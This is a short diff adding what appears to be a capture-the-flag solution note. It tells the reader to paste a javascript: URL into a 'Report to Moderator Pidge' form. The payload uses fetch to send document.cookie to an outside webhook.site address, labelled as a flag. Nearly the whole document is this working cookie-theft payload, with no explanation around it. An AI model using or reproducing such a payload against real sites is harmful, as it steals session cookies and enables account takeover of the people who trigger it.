@@ -1,0 +1,3 @@
+Paste this in "Report to Moderator Pidge" form:
+
+javascript:fetch('https://webhook.site/bda93e54-4c43-4696-8619-40d8b5985dab/?flag=' + document.cookie)
